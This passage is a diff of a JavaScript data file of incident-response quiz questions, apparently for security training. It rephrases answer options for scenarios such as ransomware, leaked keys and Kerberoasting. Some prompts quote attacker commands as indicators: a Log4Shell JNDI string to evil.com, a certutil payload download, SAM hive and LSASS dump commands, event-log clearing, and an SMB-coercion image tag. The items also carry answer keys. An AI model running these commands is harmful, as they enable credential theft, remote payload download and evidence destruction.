@@ -702,211 +702,211 @@ const DATA = {
     }
   ],
   breach: [
-    {
-      prompt: "EDR alerts show a workstation actively encrypting files with a '.locked' extension and spawning vssadmin.exe to delete shadow copies. What is your FIRST containment step?",
+        {
+      prompt: "EDR alerts show a workstation encrypting files with a '.locked' extension and spawning vssadmin.exe to delete shadow copies. What is your FIRST containment step?",
       options: [
-        "Isolate the host from the network via EDR",
-        "Reboot the workstation into Safe Mode",
-        "Delete the encrypted files and run Windows Update",
-        "Email the user asking what links they clicked"
+        "Isolate the host from the network via EDR immediately",
+        "Reboot the workstation into Windows Safe Mode right away",
+        "Delete the encrypted files and run Windows Update checks",
+        "Email the user asking which suspicious links they clicked"
       ],
-      answer: "Isolate the host from the network via EDR",
+      answer: "Isolate the host from the network via EDR immediately",
       why: "Network isolation immediately stops ransomware from spreading laterally across SMB shares while preserving volatile memory."
     },
     {
       prompt: "A developer accidentally pushed a live AWS IAM Secret Access Key to a public GitHub repository 5 minutes ago. What should you do FIRST?",
       options: [
-        "Revoke/deactivate the IAM key immediately and check CloudTrail",
-        "Delete the Git commit and force-push",
-        "Make the GitHub repository private",
-        "Wait to see if AWS sends a billing alert"
+        "Revoke the leaked IAM key immediately and audit CloudTrail",
+        "Delete the recent Git commit and force-push history changes",
+        "Switch the public GitHub repository visibility to private now",
+        "Wait to see if AWS Billing triggers an anomaly threshold"
       ],
-      answer: "Revoke/deactivate the IAM key immediately and check CloudTrail",
+      answer: "Revoke the leaked IAM key immediately and audit CloudTrail",
       why: "Bots scrape public commits within seconds; making the repo private or rewriting Git history does not invalidate a leaked key."
     },
     {
-      prompt: "SIEM logs show 4,500 failed SSH login attempts from a single foreign IP against a bastion host, followed by ONE successful login as 'deploy'. What is the immediate priority?",
+      prompt: "SIEM logs show 4,500 failed SSH login attempts from a foreign IP against a bastion host, followed by ONE successful login as 'deploy'. What is the immediate priority?",
       options: [
-        "Block the IP, disable the 'deploy' account, and kill active sessions",
-        "Change the SSH port from 22 to 2222 next week",
-        "Enable verbose logging and monitor for 24 hours",
-        "Run a vulnerability scan on the bastion host"
+        "Block the IP, disable the account, and kill active sessions",
+        "Change the SSH listening port from 22 to 2222 next week",
+        "Enable verbose debug logging and monitor traffic for 24 hours",
+        "Run an external vulnerability scan against the bastion host"
       ],
-      answer: "Block the IP, disable the 'deploy' account, and kill active sessions",
+      answer: "Block the IP, disable the account, and kill active sessions",
       why: "The attacker already succeeded; you must terminate their active session and lock the compromised account right away."
     },
     {
       prompt: "An employee reports clicking a phishing link and entering their SSO password, then approving an unexpected MFA push notification. What is your first action?",
       options: [
-        "Revoke all active SSO sessions/tokens and reset their password",
-        "Run an antivirus scan on their phone",
-        "Add the phishing domain to spam filters only",
-        "Ask the user to change their password tomorrow"
+        "Revoke all active SSO sessions and reset their password now",
+        "Run a full endpoint antivirus scan on their mobile phone",
+        "Add the phishing sender domain to email spam blocklists",
+        "Ask the user to update their password tomorrow morning"
       ],
-      answer: "Revoke all active SSO sessions/tokens and reset their password",
+      answer: "Revoke all active SSO sessions and reset their password now",
       why: "Resetting a password alone often leaves existing OAuth/session cookies active; you must explicitly revoke active sessions."
     },
     {
-      prompt: "WAF alerts show a web server receiving payloads containing '${jndi:ldap://evil.com}' in the User-Agent header, followed by outbound LDAP connections from the server. What happened?",
+      prompt: "WAF alerts show a web server receiving payloads containing '${jndi:ldap://evil.com}' in the User-Agent header, followed by outbound LDAP connections. What happened?",
       options: [
-        "Log4Shell (Log4j) JNDI injection exploitation",
-        "SQL Injection dumping the user table",
-        "Cross-Site Request Forgery (CSRF)",
-        "ARP spoofing on the local VLAN"
+        "Log4Shell (Log4j) JNDI injection exploitation in progress",
+        "Boolean-based SQL Injection dumping the customer table",
+        "Cross-Site Request Forgery hijacking admin preferences",
+        "Local VLAN ARP spoofing intercepting internal packets"
       ],
-      answer: "Log4Shell (Log4j) JNDI injection exploitation",
+      answer: "Log4Shell (Log4j) JNDI injection exploitation in progress",
       why: "The '${jndi:ldap://...}' string in headers with outbound LDAP callbacks is the hallmark of CVE-2021-44228 (Log4Shell)."
     },
     {
       prompt: "A critical zero-day vulnerability is announced for your internet-facing VPN appliance, and no vendor patch exists yet. What is the best immediate mitigation?",
       options: [
-        "Apply vendor workarounds, restrict management interfaces, and tighten ACLs",
-        "Turn off logging to save CPU cycles",
-        "Wait until the patch is released next month",
-        "Disable MFA so users can reconnect faster"
+        "Apply vendor mitigations and restrict management interfaces",
+        "Disable appliance logging to preserve memory and CPU cycles",
+        "Wait until the official firmware patch releases next month",
+        "Turn off MFA prompts so remote staff reconnect faster"
       ],
-      answer: "Apply vendor workarounds, restrict management interfaces, and tighten ACLs",
+      answer: "Apply vendor mitigations and restrict management interfaces",
       why: "When no patch exists, compensating controls like disabling vulnerable features and restricting access reduce the attack surface."
     },
     {
-      prompt: "During an investigation, you find a rogue scheduled task on a Windows server running PowerShell with '-EncodedCommand' every 15 minutes. Which incident response phase are you in when removing it?",
+      prompt: "During an investigation, you find a rogue scheduled task on a Windows server running PowerShell with '-EncodedCommand' every 15 minutes. Which IR phase removes it?",
       options: [
-        "Eradication",
-        "Preparation",
-        "Identification",
-        "Lessons Learned"
+        "Eradication phase removing attacker persistence artifacts",
+        "Preparation phase building baseline security playbooks",
+        "Identification phase triaging initial alert telemetry",
+        "Lessons Learned phase documenting post-incident reviews"
       ],
-      answer: "Eradication",
+      answer: "Eradication phase removing attacker persistence artifacts",
       why: "Removing persistence mechanisms like malicious scheduled tasks is part of Eradication after containment."
     },
     {
       prompt: "DNS logs reveal a workstation making thousands of TXT record queries to 'data.sub1.sub2.c2tunnel.net' with long base64-encoded subdomains. What is occurring?",
       options: [
-        "DNS tunneling / data exfiltration",
-        "Normal Windows Update delivery",
-        "DHCP lease renewal",
-        "NTP clock synchronization"
+        "Covert DNS tunneling for C2 or data exfiltration traffic",
+        "Standard Windows Update peer-to-peer content delivery",
+        "Routine DHCP IP address lease renewal broadcasts",
+        "Automated NTP network clock synchronization queries"
       ],
-      answer: "DNS tunneling / data exfiltration",
+      answer: "Covert DNS tunneling for C2 or data exfiltration traffic",
       why: "High-volume, high-entropy subdomains querying TXT records is classic DNS tunneling for C2 or exfiltration."
     },
     {
       prompt: "An attacker compromises a low-privilege web service account and uses 'sudo -l' to discover they can run '/usr/bin/vim' as root without a password. What technique is this?",
       options: [
-        "Privilege Escalation",
-        "Initial Access",
-        "Reconnaissance",
-        "Resource Development"
+        "Privilege Escalation abusing misconfigured sudo rules",
+        "Initial Access exploiting a public-facing web portal",
+        "Active Reconnaissance scanning external IP ranges",
+        "Resource Development staging external C2 domains"
       ],
-      answer: "Privilege Escalation",
+      answer: "Privilege Escalation abusing misconfigured sudo rules",
       why: "Abusing misconfigured sudo permissions to move from a service user to root is Privilege Escalation."
     },
     {
       prompt: "Your public-facing e-commerce site is hit with 120 Gbps of UDP traffic saturating your ISP link. Which control best mitigates this?",
       options: [
-        "Upstream ISP/CDN DDoS scrubbing and traffic filtering",
-        "Enforcing stronger password complexity",
-        "Enabling host-based disk encryption",
-        "Running an internal vulnerability scan"
+        "Upstream ISP or CDN DDoS scrubbing and traffic filtering",
+        "Enforcing longer password complexity rules on web logins",
+        "Enabling full-disk BitLocker encryption on web servers",
+        "Running an authenticated internal vulnerability scan"
       ],
-      answer: "Upstream ISP/CDN DDoS scrubbing and traffic filtering",
+      answer: "Upstream ISP or CDN DDoS scrubbing and traffic filtering",
       why: "Volumetric bandwidth saturation must be absorbed upstream before it reaches your local firewall."
     },
     {
-      prompt: "You discover an unauthorized inbox rule on a CFO's email account that forwards all emails containing 'invoice' or 'wire' to an external address. What does this indicate?",
+      prompt: "You discover an unauthorized inbox rule on a CFO's email account forwarding all messages containing 'invoice' or 'wire' to an external address. What does this indicate?",
       options: [
-        "Business Email Compromise (BEC) reconnaissance/interception",
-        "A corrupted Outlook profile",
-        "Normal calendar delegation",
-        "An expired TLS certificate"
+        "Business Email Compromise monitoring financial threads",
+        "A corrupted local Outlook OST cache file needing repair",
+        "Standard executive assistant calendar delegation rules",
+        "An expired TLS certificate on the mail relay gateway"
       ],
-      answer: "Business Email Compromise (BEC) reconnaissance/interception",
+      answer: "Business Email Compromise monitoring financial threads",
       why: "Attackers set stealth forwarding rules on executive mailboxes to monitor financial threads and hijack payments."
     },
     {
-      prompt: "A forensic investigator needs to image a compromised server's hard drive for potential legal proceedings. What must be done to preserve evidentiary integrity?",
+      prompt: "A forensic investigator needs to image a compromised server's hard drive for legal proceedings. What must be done to preserve evidentiary integrity?",
       options: [
-        "Use a hardware write-blocker and compute cryptographic hashes (SHA-256)",
-        "Copy the files onto a USB flash drive using File Explorer",
-        "Run antivirus cleanup before imaging",
+        "Use a hardware write-blocker and compute SHA-256 hashes",
+        "Copy system folders onto a USB flash drive via Explorer",
+        "Run endpoint antivirus cleanup tools prior to imaging",
         "Compress the C: drive into a ZIP archive on the same disk"
       ],
-      answer: "Use a hardware write-blocker and compute cryptographic hashes (SHA-256)",
+      answer: "Use a hardware write-blocker and compute SHA-256 hashes",
       why: "Write-blockers prevent altering timestamps/sectors, and hashes prove the forensic image matches the original."
     },
     {
       prompt: "EDR flags 'lsass.exe' being accessed by an unsigned binary 'procdump64.exe' in C:\\Temp. What is the attacker attempting?",
       options: [
-        "Credential dumping from memory",
-        "Clearing Windows Event Logs",
-        "Creating a local firewall rule",
-        "Defragmenting the system drive"
+        "Dumping credentials and hashes from LSASS memory",
+        "Clearing historical Windows Security Event Log entries",
+        "Adding an inbound firewall exception for remote access",
+        "Defragmenting the primary NTFS operating system volume"
       ],
-      answer: "Credential dumping from memory",
+      answer: "Dumping credentials and hashes from LSASS memory",
       why: "Dumping LSASS memory extracts NTLM hashes and Kerberos tickets for credential theft."
     },
     {
       prompt: "A security analyst notices outbound SMB (port 445) connections from an internal workstation to 50 different internal workstations within 10 seconds. What is this behavior?",
       options: [
-        "Internal network scanning / lateral movement",
-        "Standard web browsing",
-        "Routine DNS resolution",
-        "Cloud backup synchronization"
+        "Internal network scanning and lateral movement sweeps",
+        "Routine employee web browsing across intranet portals",
+        "Standard recursive DNS name resolution lookups",
+        "Scheduled cloud backup synchronization tasks"
       ],
-      answer: "Internal network scanning / lateral movement",
+      answer: "Internal network scanning and lateral movement sweeps",
       why: "Workstations rarely initiate rapid SMB sweeps across dozens of peers; this indicates worm propagation or lateral scanning."
     },
     {
       prompt: "An S3 bucket containing customer PII was mistakenly set to 'Public Read' for 3 days. How do you determine if anyone accessed the files?",
       options: [
-        "Review S3 Server Access Logs or AWS CloudTrail data events",
-        "Check local Windows Event Viewer",
-        "Run nmap against the S3 bucket URL",
-        "Enable MFA Delete and assume no one saw it"
+        "Review S3 Server Access Logs and CloudTrail data events",
+        "Inspect local Windows Event Viewer logs on workstations",
+        "Run an Nmap port scan against the public S3 bucket URL",
+        "Enable S3 MFA Delete and assume nobody downloaded files"
       ],
-      answer: "Review S3 Server Access Logs or AWS CloudTrail data events",
+      answer: "Review S3 Server Access Logs and CloudTrail data events",
       why: "S3 access logs and CloudTrail object-level logs record GET requests and source IPs."
     },
     {
       prompt: "A user plugs an unknown USB drive found in the parking lot into their corporate laptop, and it immediately types keystrokes opening PowerShell. What attack is this?",
       options: [
-        "BadUSB / HID spoofing attack",
-        "SQL Injection",
-        "BGP Hijacking",
-        "Clickjacking"
+        "BadUSB Human Interface Device keystroke injection",
+        "Blind SQL Injection extracting database records",
+        "External BGP route hijacking redirecting traffic",
+        "Browser UI redressing and iframe clickjacking"
       ],
-      answer: "BadUSB / HID spoofing attack",
+      answer: "BadUSB Human Interface Device keystroke injection",
       why: "Malicious USB devices emulate Human Interface Devices (keyboards) to inject automated commands at superhuman speed."
     },
     {
       prompt: "After containing and eradicating a malware outbreak, what must happen before returning affected systems to production?",
       options: [
-        "Restore from clean verified backups, patch the root cause, and monitor closely",
-        "Immediately reconnect all machines without changing passwords",
-        "Delete all SIEM logs to start fresh",
-        "Disable EDR so production apps run faster"
+        "Restore clean backups, patch root cause, and monitor",
+        "Reconnect all workstations without rotating credentials",
+        "Wipe all historical SIEM logs to start with a clean slate",
+        "Disable endpoint EDR sensors so apps launch faster"
       ],
-      answer: "Restore from clean verified backups, patch the root cause, and monitor closely",
+      answer: "Restore clean backups, patch root cause, and monitor",
       why: "Recovery requires rebuilding/restoring clean systems and closing the initial entry vector so re-infection doesn't happen."
     },
     {
       prompt: "Security logs show a single user account authenticating from New York at 10:02 AM and from London at 10:09 AM using the same browser user-agent. What is this called?",
       options: [
-        "Impossible travel",
-        "Split-tunnel VPN",
-        "Round-robin DNS",
-        "Port forwarding"
+        "Impossible travel indicating stolen credentials",
+        "Split-tunnel VPN routing local internet traffic",
+        "Round-robin DNS load balancing across regions",
+        "Dynamic SSH local port forwarding tunnels"
       ],
-      answer: "Impossible travel",
+      answer: "Impossible travel indicating stolen credentials",
       why: "Authenticating from two geographically distant locations within an impossible transit window signals stolen credentials or session cookies."
     },
     {
-      prompt: "A web application's database error message 'You have an error in your SQL syntax' appears on the live login page when a single quote (') is entered. What is the fastest protective measure while developers fix the code?",
+      prompt: "A web application's database error message appears on the live login page when a single quote (') is entered. What is the fastest protective measure while developers fix the code?",
       options: [
         "Deploy a WAF virtual patch rule blocking SQLi patterns",
-        "Disable HTTPS on the web server",
-        "Grant the web app database 'sa' privileges",
-        "Hide the URL bar in CSS"
+        "Disable HTTPS encryption on the public web server",
+        "Grant the web application database 'sa' admin rights",
+        "Hide the browser address bar using frontend CSS rules"
       ],
       answer: "Deploy a WAF virtual patch rule blocking SQLi patterns",
       why: "Virtual patching at the WAF blocks malicious SQL characters immediately while developers implement parameterized queries."
@@ -914,197 +914,197 @@ const DATA = {
     {
       prompt: "Following a major security incident, the team holds a structured meeting to review what worked, what failed, and how to update playbooks. Which phase is this?",
       options: [
-        "Post-Incident Activity / Lessons Learned",
-        "Containment",
-        "Detection & Analysis",
-        "Weaponization"
+        "Lessons Learned and Post-Incident Review phase",
+        "Initial Containment and Network Isolation phase",
+        "Detection and Alert Triage Analysis phase",
+        "Pre-Attack Threat Weaponization phase"
       ],
-      answer: "Post-Incident Activity / Lessons Learned",
+      answer: "Lessons Learned and Post-Incident Review phase",
       why: "Documenting timelines, root causes, and improvements occurs in the Post-Incident / Lessons Learned phase."
-    }
-      ,{
+    },
+    {
       prompt: "EDR detects 'reg.exe save hklm\\sam C:\\Windows\\Temp\\sam.save' followed by 'system.save'. What is the attacker doing?",
       options: [
-        "Dumping local Windows password hashes from the registry",
-        "Backing up printer driver settings",
-        "Repairing corrupted Windows Update keys",
-        "Enabling BitLocker drive encryption"
+        "Dumping local Windows password hashes from registry",
+        "Backing up network printer driver configurations",
+        "Repairing corrupted Windows Update registry keys",
+        "Enabling BitLocker TPM full-disk drive encryption"
       ],
-      answer: "Dumping local Windows password hashes from the registry",
+      answer: "Dumping local Windows password hashes from registry",
       why: "Saving the SAM and SYSTEM registry hives allows offline extraction of local NTLM password hashes."
     },
     {
       prompt: "CloudTrail shows an EC2 instance role suddenly calling 'iam:CreateUser' and 'iam:AttachUserPolicy' for AdministratorAccess. What likely happened?",
       options: [
-        "Server-Side Request Forgery (SSRF) stole credentials from IMDS",
-        "An AWS auto-scaling group added a healthy node",
-        "CloudWatch triggered a routine billing alarm",
-        "S3 lifecycle rules archived old logs"
+        "SSRF attack stole IAM credentials from EC2 metadata",
+        "An AWS Auto Scaling group launched a healthy node",
+        "CloudWatch triggered a routine monthly billing alarm",
+        "S3 lifecycle policies archived older audit logs"
       ],
-      answer: "Server-Side Request Forgery (SSRF) stole credentials from IMDS",
+      answer: "SSRF attack stole IAM credentials from EC2 metadata",
       why: "Attackers exploit SSRF to query the EC2 Instance Metadata Service (169.254.169.254) and escalate privileges with the instance's IAM role."
     },
     {
       prompt: "A Kubernetes pod running an outdated web app spawns '/bin/sh' and mounts '/var/run/docker.sock' from the host node. What is the immediate risk?",
       options: [
-        "Container escape to full root control of the host node",
-        "DNS cache poisoning on external resolvers",
-        "Exhaustion of available SSL certificates",
-        "Automatic deletion of cloud billing history"
+        "Container escape to full root control of host node",
+        "DNS cache poisoning on external public resolvers",
+        "Immediate exhaustion of TLS web certificates",
+        "Automatic deletion of cloud account billing history"
       ],
-      answer: "Container escape to full root control of the host node",
+      answer: "Container escape to full root control of host node",
       why: "Access to the host's Docker socket allows creating a privileged container mounted to the host filesystem."
     },
     {
       prompt: "Active Directory telemetry shows a single user account requesting Kerberos TGS tickets for 45 different service principal names (SPNs) within 3 seconds. What attack is underway?",
       options: [
-        "Kerberoasting",
-        "Golden Ticket forgery",
-        "SYN flood denial of service",
-        "BGP route hijacking"
+        "Kerberoasting harvesting service account TGS hashes",
+        "Golden Ticket forgery using the KRBTGT account hash",
+        "Volumetric SYN flood denial of service attack",
+        "External BGP route hijacking redirecting traffic"
       ],
-      answer: "Kerberoasting",
+      answer: "Kerberoasting harvesting service account TGS hashes",
       why: "Rapidly requesting TGS tickets for multiple SPNs allows an attacker to crack service account passwords offline."
     },
     {
-      prompt: "Your API gateway logs show a user incrementing '/api/v1/invoices/1041' to '/api/v1/invoices/1042', '1043', and '1044' while successfully downloading other customers' PDFs. What vulnerability is being exploited?",
+      prompt: "Your API gateway logs show a user incrementing '/api/v1/invoices/1041' to '1042', '1043', and '1044' while successfully downloading other customers' PDFs. What vulnerability is being exploited?",
       options: [
         "Broken Object Level Authorization (BOLA / IDOR)",
-        "Cross-Site Request Forgery (CSRF)",
-        "Server-Side Template Injection (SSTI)",
-        "XML External Entity (XXE) injection"
+        "Cross-Site Request Forgery (CSRF) token bypass",
+        "Server-Side Template Injection (SSTI) execution",
+        "XML External Entity (XXE) local file disclosure"
       ],
       answer: "Broken Object Level Authorization (BOLA / IDOR)",
       why: "Failing to verify that the authenticated user owns the requested object ID lets attackers enumerate records."
     },
     {
-      prompt: "An employee gives notice they are joining a direct competitor and downloads 14 GB of proprietary CAD schematics to a personal Google Drive at 11:30 PM. What is your FIRST step?",
+      prompt: "An employee gives notice they are joining a competitor and downloads 14 GB of proprietary CAD schematics to a personal Google Drive at 11:30 PM. What is your FIRST step?",
       options: [
-        "Suspend account/revoke sessions and preserve DLP/cloud audit logs",
-        "Confront the employee in person without notifying HR or Legal",
-        "Format the employee's workstation immediately",
-        "Post the incident details in the public company Slack"
+        "Suspend account sessions and preserve DLP audit logs",
+        "Confront the employee directly without notifying HR",
+        "Format the employee's corporate laptop immediately",
+        "Post the investigation details in public Slack channels"
       ],
-      answer: "Suspend account/revoke sessions and preserve DLP/cloud audit logs",
+      answer: "Suspend account sessions and preserve DLP audit logs",
       why: "Insider data theft requires halting ongoing exfiltration while preserving forensic evidence for HR and Legal."
     },
     {
       prompt: "A Linux web server's '/etc/ld.so.preload' file was modified to point to '/dev/shm/.libnet.so'. What persistence technique is this?",
       options: [
-        "Shared library hijacking / userland rootkit",
-        "Cron job scheduling",
-        "SSH authorized_keys injection",
-        "Systemd timer unit creation"
+        "Shared library hijacking and userland rootkit hook",
+        "Scheduled root cron job execution persistence",
+        "Rogue SSH authorized_keys backdoor injection",
+        "Malicious systemd timer service unit creation"
       ],
-      answer: "Shared library hijacking / userland rootkit",
+      answer: "Shared library hijacking and userland rootkit hook",
       why: "'/etc/ld.so.preload' forces every dynamically linked program to load the attacker's malicious shared library first."
     },
     {
       prompt: "During triage, you find an attacker ran 'wevtutil cl Security' and 'wevtutil cl System' on a domain controller. Where can you still find evidence of their lateral movement?",
       options: [
-        "Centralized SIEM logs, Sysmon logs, and endpoint network telemetry",
-        "Nowhere—clearing those two logs erases all network history",
-        "The workstation's Recycle Bin",
-        "Browser autocomplete cache"
+        "Centralized SIEM logs, Sysmon, and firewall telemetry",
+        "Nowhere since clearing those logs erases all history",
+        "Inside the domain controller's local Recycle Bin",
+        "Inside local web browser autocomplete form caches"
       ],
-      answer: "Centralized SIEM logs, Sysmon logs, and endpoint network telemetry",
+      answer: "Centralized SIEM logs, Sysmon, and firewall telemetry",
       why: "Off-host SIEM forwarding and operational logs like Sysmon/Firewall logs remain intact even if local Windows logs are wiped."
     },
     {
       prompt: "A newly installed npm package in your CI/CD build pipeline makes an outbound HTTP POST containing 'process.env' variables to an unfamiliar IP. What happened?",
       options: [
-        "Supply-chain dependency confusion / malicious package compromise",
-        "Standard npm registry health check",
-        "TLS certificate pinning validation",
-        "Automated unit test coverage reporting"
+        "Supply-chain malicious package exfiltrating secrets",
+        "Routine npm public registry package health check",
+        "Standard TLS certificate pinning validation probe",
+        "Automated unit test code coverage metric upload"
       ],
-      answer: "Supply-chain dependency confusion / malicious package compromise",
+      answer: "Supply-chain malicious package exfiltrating secrets",
       why: "Malicious open-source packages frequently exfiltrate CI/CD environment secrets like AWS keys and npm tokens during install."
     },
     {
       prompt: "EDR alerts on 'certutil.exe -urlcache -split -f http://192.0.2 C:\\Users\\Public\\a.dll'. What is certutil being abused for?",
       options: [
-        "Living-off-the-Land (LOLBin) ingress tool transfer",
-        "Renewing an expired internal TLS certificate",
-        "Encrypting the user's Documents folder",
-        "Repairing corrupted Active Directory schemas"
+        "Living-off-the-Land ingress remote payload transfer",
+        "Renewing an expired internal enterprise TLS cert",
+        "Encrypting sensitive files in the Documents folder",
+        "Repairing corrupted Active Directory schema objects"
       ],
-      answer: "Living-off-the-Land (LOLBin) ingress tool transfer",
+      answer: "Living-off-the-Land ingress remote payload transfer",
       why: "Attackers abuse built-in signed Windows utilities like certutil.exe to download malicious payloads without bringing their own downloader."
     },
     {
-      prompt: "A healthcare clinic's EHR database is encrypted by ransomware, and attackers demand $500,000 while threatening to publish patient records. What regulatory obligation is triggered alongside technical recovery?",
+      prompt: "A healthcare clinic's EHR database is encrypted by ransomware, and attackers threaten to publish patient records. What regulatory obligation is triggered alongside recovery?",
       options: [
-        "HIPAA breach notification assessment and legal counsel engagement",
-        "Publishing the ransom note on social media",
-        "Paying the ransom from an employee's personal card",
-        "Turning off all patient monitors permanently"
+        "HIPAA breach notification assessment and legal review",
+        "Publishing the ransom demand publicly on social media",
+        "Paying the ransom using an employee's personal card",
+        "Shutting down all clinical patient monitors permanently"
       ],
-      answer: "HIPAA breach notification assessment and legal counsel engagement",
+      answer: "HIPAA breach notification assessment and legal review",
       why: "Double-extortion ransomware involving ePHI triggers statutory breach notification timelines under HIPAA."
     },
     {
       prompt: "Network flow logs show an internal IoT security camera initiating outbound TLS connections every 60.00 seconds to a newly registered domain. What is this pattern called?",
       options: [
-        "Command-and-Control (C2) beaconing",
-        "DHCP lease broadcast",
-        "Spanning Tree Protocol election",
-        "DNS zone transfer"
+        "Periodic Command-and-Control (C2) malware beaconing",
+        "Routine local subnet DHCP IP lease broadcasts",
+        "Spanning Tree Protocol root bridge election frames",
+        "Authoritative secondary DNS zone transfer sync"
       ],
-      answer: "Command-and-Control (C2) beaconing",
+      answer: "Periodic Command-and-Control (C2) malware beaconing",
       why: "Fixed-interval periodic outbound connections from an IoT device strongly indicate C2 check-ins."
     },
     {
       prompt: "An attacker compromises a service principal in Azure/Entra ID and adds a new client secret to it. Why is this dangerous even after you reset user passwords?",
       options: [
-        "The attacker retains programmatic API access via the rogue app secret",
-        "It disables local BitLocker on all laptops",
-        "It rewrites BIOS firmware across the subnet",
-        "It forces all DNS queries to use IPv6"
+        "Attacker retains API access via the rogue app secret",
+        "It automatically disables BitLocker on all laptops",
+        "It overwrites motherboard BIOS firmware on servers",
+        "It forces all internal DNS queries over IPv6 tunnels"
       ],
-      answer: "The attacker retains programmatic API access via the rogue app secret",
+      answer: "Attacker retains API access via the rogue app secret",
       why: "Adding a secondary credential to an enterprise app or service principal provides persistent, password-independent access."
     },
     {
-      prompt: "A user reports their browser repeatedly prompts for NTLM authentication when visiting an internal SharePoint page that was defaced with an external image tag '<img src=\"file://198.51.100.9/a.png\">'. What is the attacker capturing?",
+      prompt: "A user's browser repeatedly prompts for NTLM authentication when visiting a defaced internal page containing '<img src=\"file://198.51.100.9/a.png\">'. What is the attacker capturing?",
       options: [
-        "NetNTLMv2 password hashes via SMB authentication coercion",
+        "NetNTLMv2 password hashes via SMB coercion",
         "Plaintext credit card numbers from Chrome autofill",
-        "Wi-Fi WPA3 pre-shared keys",
-        "Hardware TPM endorsement keys"
+        "Wireless WPA3 enterprise pre-shared passphrases",
+        "Hardware TPM cryptographic endorsement keys"
       ],
-      answer: "NetNTLMv2 password hashes via SMB authentication coercion",
+      answer: "NetNTLMv2 password hashes via SMB coercion",
       why: "Forcing Windows to connect to a remote SMB share sends the user's NetNTLMv2 challenge/response hash for offline cracking or relaying."
     },
     {
       prompt: "You discover an unauthorized 'authorized_keys' entry in '/root/.ssh/' on a production database server. After removing the key, what else MUST you check?",
       options: [
-        "Other servers sharing SSH keys, cron jobs, systemd services, and active processes",
-        "Only the monitor brightness settings",
-        "Whether the server's mouse driver is up to date",
-        "Local browser bookmarks"
+        "Peer servers sharing keys, cron jobs, and processes",
+        "Only the server's local display brightness settings",
+        "Whether the console USB mouse driver is updated",
+        "Saved bookmarks inside the local Firefox profile"
       ],
-      answer: "Other servers sharing SSH keys, cron jobs, systemd services, and active processes",
+      answer: "Peer servers sharing keys, cron jobs, and processes",
       why: "Attackers rarely leave only one persistence backdoor and often pivot using keys found on the compromised host."
     },
     {
-      prompt: "WAF logs show a single IP sending 15,000 POST requests/minute to '/api/login' using a list of leaked email/password pairs from another breach. What attack is this?",
+      prompt: "WAF logs show a single IP sending 15,000 POST requests/minute to '/api/login' using leaked email/password pairs from another breach. What attack is this?",
       options: [
-        "Credential stuffing",
-        "Password spraying",
-        "ARP cache poisoning",
-        "Session fixation"
+        "Automated credential stuffing using breached pairs",
+        "Low-and-slow password spraying across accounts",
+        "Local network ARP cache poisoning interception",
+        "HTTP session fixation forcing static cookie IDs"
       ],
-      answer: "Credential stuffing",
+      answer: "Automated credential stuffing using breached pairs",
       why: "Testing known username-password pairs from third-party breaches at high speed is credential stuffing."
     },
     {
       prompt: "An attacker tests one single password ('Winter2026!') across 2,500 corporate email accounts once every 45 minutes. Why do they space out the attempts?",
       options: [
         "Password spraying to evade account lockout thresholds",
-        "To warm up the SMTP mail relay queue",
-        "Because Kerberos tickets expire every 45 minutes",
-        "To avoid triggering DHCP lease exhaustion"
+        "Warming up the outbound SMTP mail relay queue",
+        "Matching 45-minute Kerberos TGT expiration timers",
+        "Preventing DHCP server IP address pool exhaustion"
       ],
       answer: "Password spraying to evade account lockout thresholds",
       why: "Trying one common password across many accounts slowly avoids locking out individual users."
@@ -1112,120 +1112,120 @@ const DATA = {
     {
       prompt: "During a breach, you need to collect RAM from a compromised Windows laptop before shutting it down. Why is memory capture critical?",
       options: [
-        "It holds decrypted payloads, network sockets, and injected code that never touch disk",
-        "It permanently erases malware from the motherboard",
-        "It automatically patches the Windows kernel",
-        "It converts NTFS partitions to FAT32"
+        "It preserves decrypted payloads, sockets, and keys",
+        "It permanently wipes rootkits from the motherboard",
+        "It automatically patches vulnerable kernel drivers",
+        "It converts encrypted NTFS drives into FAT32 volumes"
       ],
-      answer: "It holds decrypted payloads, network sockets, and injected code that never touch disk",
+      answer: "It preserves decrypted payloads, sockets, and keys",
       why: "Fileless malware and active encryption keys reside in volatile memory and vanish upon reboot."
     },
     {
       prompt: "A cloud storage bucket policy was altered to allow 'Principal: *' with 's3:GetObject'. Which security principle was violated?",
       options: [
-        "Principle of Least Privilege",
-        "Separation of Duties",
-        "Non-Repudiation",
-        "Defense in Depth"
+        "Principle of Least Privilege restricting access",
+        "Separation of Duties splitting admin approvals",
+        "Cryptographic Non-Repudiation of user actions",
+        "Layered Defense in Depth network segmentation"
       ],
-      answer: "Principle of Least Privilege",
+      answer: "Principle of Least Privilege restricting access",
       why: "Granting wildcard public read access violates least privilege by exposing resources to unauthorized principals."
     },
     {
       prompt: "EDR flags 'rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump 644 C:\\Temp\\dump.bin full'. Which process is PID 644 almost certainly?",
       options: [
-        "lsass.exe",
-        "notepad.exe",
-        "calc.exe",
-        "spoolsv.exe"
+        "lsass.exe holding Windows credentials in memory",
+        "notepad.exe editing a local plain-text document",
+        "calc.exe running standard desktop arithmetic",
+        "spoolsv.exe managing local network print queues"
       ],
-      answer: "lsass.exe",
+      answer: "lsass.exe holding Windows credentials in memory",
       why: "Abusing comsvcs.dll's MiniDump export is a well-known LOLBin technique to dump LSASS process memory."
     },
     {
-      prompt: "An attacker gains access to a build server and modifies a software update binary before it is signed with your company's valid code-signing certificate. What must you do once discovered?",
+      prompt: "An attacker compromises a build server and modifies a software update binary before it is signed with your company's code-signing certificate. What must you do once discovered?",
       options: [
-        "Revoke the compromised code-signing certificate, rebuild from clean source, and notify customers",
-        "Simply rename the installer file and re-upload it",
-        "Keep using the certificate until its normal expiration date",
-        "Disable HTTPS on the download server"
+        "Revoke the signing cert, rebuild clean, and notify",
+        "Rename the installer package and re-upload to CDN",
+        "Continue using the certificate until normal expiry",
+        "Disable HTTPS redirects on the download portal"
       ],
-      answer: "Revoke the compromised code-signing certificate, rebuild from clean source, and notify customers",
+      answer: "Revoke the signing cert, rebuild clean, and notify",
       why: "Any binary signed by a compromised certificate can be trusted by OS Gatekeeper/SmartScreen controls until the cert is revoked."
     },
     {
-      prompt: "A user approves an OAuth consent prompt for a third-party app named 'MailCleaner' which requests 'Mail.ReadWrite' and 'MailboxSettings.ReadWrite'. How do you remediate this?",
+      prompt: "A user approves an OAuth consent prompt for a third-party app named 'MailCleaner' requesting 'Mail.ReadWrite'. How do you remediate this?",
       options: [
-        "Revoke the enterprise application's OAuth grant/consent in the identity provider",
-        "Clear the user's browser cookies only",
-        "Reinstall Microsoft Word on the user's PC",
-        "Change the user's desktop wallpaper"
+        "Revoke the app's OAuth consent grant in your IdP",
